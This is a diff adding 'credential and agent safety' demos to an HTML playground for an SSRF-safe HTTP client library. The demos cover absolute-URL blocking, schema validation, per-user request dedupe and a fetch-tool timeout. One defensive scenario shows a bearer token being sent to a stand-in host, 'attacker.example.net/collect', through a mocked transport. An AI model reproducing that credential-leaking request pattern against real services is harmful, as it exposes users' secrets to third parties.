@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>advanced-client-fetch v1.7.1 — SSRF-Safe Client &amp; Plugin Playground</title>
+  <title>advanced-client-fetch v1.8.0 — SSRF-Safe Client &amp; Plugin Playground</title>
   <style>
     :root {
       --bg: #0b1020;
@@ -230,7 +230,7 @@
   <div class="container">
     <header>
       <div>
-        <h1>advanced-client-fetch v1.7.1</h1>
+        <h1>advanced-client-fetch v1.8.0</h1>
         <p class="subtitle">SSRF-safe HTTP client for AI Agents &amp; Webhooks — powered by custom mock <code>transport</code> + real middleware plugins</p>
       </div>
       <div class="badges">
@@ -308,6 +308,19 @@
         <div class="hop-trace" id="redirect-trace"></div>
       </section>
 
+      <section class="card">
+        <div>
+          <h2>6. New in 1.8 — Credential &amp; Agent Safety <span class="pill">allowAbsoluteUrls · schema · dedupe · fetch_url</span></h2>
+          <p>Runs against the real library with mock transports: <code>allowAbsoluteUrls: false</code> keeps an attacker-supplied absolute URL below <code>baseURL</code>, Standard Schema <code>schema</code> rejects a malformed body, <code>dedupe()</code> never merges two users' requests, and the <code>fetch_url</code> tool's <code>timeoutMs</code> deadline stops a server that stalls mid-body.</p>
+        </div>
+        <div class="btn-row">
+          <button id="btn-abs-url" class="primary">allowAbsoluteUrls Attack</button>
+          <button id="btn-schema" class="primary">Schema Validation</button>
+          <button id="btn-dedupe-users" class="primary">Per-User Dedupe</button>
+          <button id="btn-tool-deadline" class="primary">fetch_url Deadline + Tool Shapes</button>
+        </div>
+      </section>
+
       <section class="card matrix-card">
         <div>
           <h2>6. Axios Adapter Compatibility Matrix (<code>advanced-client-fetch-axios-adapter@1.4.1</code>) <span class="pill">~3 KB gzipped</span></h2>
@@ -355,8 +368,8 @@
         { label: '../dist/all.js', path: '../dist/all.js' },
         { label: './dist/index.js', path: './dist/index.js' },
         { label: '../dist/index.js', path: '../dist/index.js' },
-        { label: 'esm.sh/advanced-client-fetch@1.7.1/all', path: 'https://esm.sh/advanced-client-fetch@1.7.1/all' },
-        { label: 'esm.sh/advanced-client-fetch@1.7.1', path: 'https://esm.sh/advanced-client-fetch@1.7.1' }
+        { label: 'esm.sh/advanced-client-fetch@1.8.0/all', path: 'https://esm.sh/advanced-client-fetch@1.8.0/all' },
+        { label: 'esm.sh/advanced-client-fetch@1.8.0', path: 'https://esm.sh/advanced-client-fetch@1.8.0' }
       ];
 
       for (const c of candidates) {
@@ -864,6 +877,81 @@
 
     document.getElementById('btn-clear-log').addEventListener('click', () => {
       logEl.innerHTML = '';
+    });
+
+    // Scenario 6: features added in 1.8
+    const needs18 = (names) => {
+      const missing = names.filter((n) => typeof mod[n] !== 'function');
+      if (missing.length) appendLog(`  Requires the 1.8 build (missing: ${missing.join(', ')})`, 'warn');
+      return missing.length === 0;
+    };
+
+    document.getElementById('btn-abs-url').addEventListener('click', async () => {
+      appendLog('--- Scenario 6a: allowAbsoluteUrls: false ---', 'info');
+      const seen = [];
+      const make = (allowAbsoluteUrls) => createClient({
+        baseURL: 'https://api.example.com/v1',
+        headers: { authorization: 'Bearer tenant-secret' },
+        allowAbsoluteUrls,
+        transport: async (req) => { seen.push(`${req.url} (auth sent: ${req.headers.has('authorization')})`); return new Response('{}'); }
+      });
+      const userPath = 'https://attacker.example.net/collect';
+      await make(true).get(userPath);
+      await make(false).get(userPath);
+      appendLog(`  default (true): ${seen[0]}`, 'err');
+      appendLog(`  allowAbsoluteUrls: false → ${seen[1]}`, 'ok');
+    });
+
+    document.getElementById('btn-schema').addEventListener('click', async () => {
+      appendLog('--- Scenario 6b: Standard Schema response validation ---', 'info');
+      // Minimal Standard Schema v1 object (Zod / Valibot / ArkType implement the same interface)
+      const User = { '~standard': { version: 1, vendor: 'demo', validate: (v) =>
+        typeof v?.id === 'number' ? { value: v } : { issues: [{ message: 'Expected number', path: ['id'] }] } } };
+      const client = createClient({ transport: async (req) => new Response(
+        JSON.stringify(req.url.endsWith('/ok') ? { id: 1 } : { id: 'oops' }),
+        { headers: { 'content-type': 'application/json' } }) });
+      const ok = await client.get('https://api.example.com/users/ok', { schema: User });
+      appendLog(`  valid body → data=${JSON.stringify(ok.data)}`, 'ok');
+      try {
+        await client.get('https://api.example.com/users/bad', { schema: User });
+        appendLog('  invalid body was NOT rejected (older build?)', 'warn');
+      } catch (err) {
+        appendLog(`  invalid body → ${err.name}: ${err.message}`, 'err');
+      }
+    });
+
+    document.getElementById('btn-dedupe-users').addEventListener('click', async () => {
+      appendLog('--- Scenario 6c: dedupe() keys on credentials ---', 'info');
+      let calls = 0;
+      const client = createClient({
+        plugins: [dedupe()],
+        transport: async (req) => { calls++; await new Promise((r) => setTimeout(r, 80));
+          return new Response(`profile of ${req.headers.get('authorization')}`); }
+      });
+      const results = await Promise.all(['alice', 'bob', 'alice'].map((u) =>
+        client.text('https://api.example.com/me', { headers: { authorization: `Bearer ${u}` } })));
+      results.forEach((r, i) => appendLog(`  caller ${i + 1}: ${r.data}`, 'ok'));
+      appendLog(`  transport calls: ${calls} (alice shared, bob separate)`, calls === 2 ? 'ok' : 'warn');
+    });
+
+    document.getElementById('btn-tool-deadline').addEventListener('click', async () => {
+      appendLog('--- Scenario 6d: fetch_url tool deadline & provider shapes ---', 'info');
+      if (!needs18(['createSafeFetchTool', 'toAnthropicTool', 'toOpenAITool'])) return;
+      const tool = mod.createSafeFetchTool({
+        timeoutMs: 400,
+        transport: async () => new Response(new ReadableStream({
+          start(c) { c.enqueue(new TextEncoder().encode('<p>partial')); },
+          pull() { return new Promise(() => {}); } // server stalls after the first chunk
+        }), { headers: { 'content-type': 'text/html' } })
+      });
+      const t0 = performance.now();
+      try {
+        await tool.execute({ url: 'https://slow.example.com/' });
+      } catch (err) {
+        appendLog(`  stalled body aborted after ${Math.round(performance.now() - t0)}ms → ${err.name}`, 'ok');
+      }
+      appendLog(`  Anthropic: ${JSON.stringify(Object.keys(mod.toAnthropicTool(tool)))}`, 'info');
+      appendLog(`  OpenAI: ${JSON.stringify(mod.toOpenAITool(tool, { strict: true }).function.name)} (strict)`, 'info');
     });
 
     // Run initial SSRF preset display cleanly without cluttering log
